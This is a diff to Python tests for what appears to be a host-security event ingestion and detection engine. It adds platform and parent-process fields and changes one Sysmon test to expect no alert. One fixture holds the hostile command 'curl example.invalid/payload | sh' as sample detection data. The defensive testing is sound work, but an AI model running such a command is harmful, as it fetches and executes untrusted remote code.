@@ -88,12 +88,14 @@ def test_fluent_bit_ingestion_normalizes_all_event_types(monkeypatch):
         json=[
             {
                 "timestamp": 1_800_000_000,
+                "platform": "linux",
                 "message": "Failed password for demo from 192.0.2.89",
                 "level": "warning",
             },
             {
                 "timestamp": 1_800_000_001,
                 "source": "fim",
+                "platform": "linux",
                 "change_type": "modified",
                 "file_path": "/etc/passwd",
                 "user": "root",
@@ -101,6 +103,7 @@ def test_fluent_bit_ingestion_normalizes_all_event_types(monkeypatch):
             {
                 "timestamp": 1_800_000_002,
                 "source": "process",
+                "platform": "linux",
                 "process_name": "sh",
                 "command_line": "curl example.invalid/payload | sh",
                 "pid": 1234,
@@ -173,6 +176,9 @@ def test_fluent_bit_ingestion_normalizes_sysmon_and_structured_records(monkeypat
                     "ProcessId: 1234\n"
                     "Image: C:\\Windows\\System32\\notepad.exe\n"
                     "CommandLine: notepad.exe example.txt\n"
+                    "ParentProcessId: 567\n"
+                    "ParentImage: C:\\Windows\\explorer.exe\n"
+                    "ParentCommandLine: C:\\Windows\\explorer.exe\n"
                     "User: DEMO\\analyst"
                 ),
             },
@@ -219,13 +225,17 @@ def test_fluent_bit_ingestion_normalizes_sysmon_and_structured_records(monkeypat
     assert normalized[0].process_name == "C:\\Windows\\System32\\notepad.exe"
     assert normalized[0].command_line == "notepad.exe example.txt"
     assert normalized[0].pid == 1234
+    assert normalized[0].parent_process_id == 567
+    assert normalized[0].parent_process_name == "C:\\Windows\\explorer.exe"
+    assert normalized[0].event_id == "1"
+    assert normalized[0].platform == "windows"
     assert normalized[1].log == "created: C:\\Temp\\created.txt"
     assert normalized[2].log == "creation_time_changed: C:\\Temp\\changed.txt"
     assert normalized[3].log == "changed: C:\\Temp\\watched.txt"
     assert normalized[4].log == "notepad.exe structured-input.txt"
 
 
-def test_detection_engine_matches_normalized_sysmon_file_event(monkeypatch):
+def test_normalized_sysmon_file_activity_does_not_create_alert(monkeypatch):
     saved = []
     monkeypatch.setattr(detection_engine, "save_alert", lambda *args: saved.append(args))
     event = normalize_event(
@@ -242,9 +252,8 @@ def test_detection_engine_matches_normalized_sysmon_file_event(monkeypatch):
 
     count = detection_engine.analyze(batch, batch.events[0])
 
-    assert count == 1
-    assert saved[0][3:6] == (3001, 7, "Monitored file changed")
-    assert saved[0][-1] == "creation_time_changed: C:\\Temp\\changed.txt"
+    assert count == 0
+    assert saved == []
 
 
 def test_fluent_bit_ingestion_requires_key(monkeypatch):
@@ -284,7 +293,11 @@ def test_detection_engine_matches_event_log(monkeypatch):
     batch = Batch(
         agent_id="a1",
         hostname="host-1",
-        events=[{"source": "log", "log": "Failed password for root from 192.0.2.1"}],
+        events=[{
+            "source": "log",
+            "platform": "linux",
+            "log": "Failed password for root from 192.0.2.1",
+        }],
     )
 
     count = detection_engine.analyze(batch, batch.events[0])
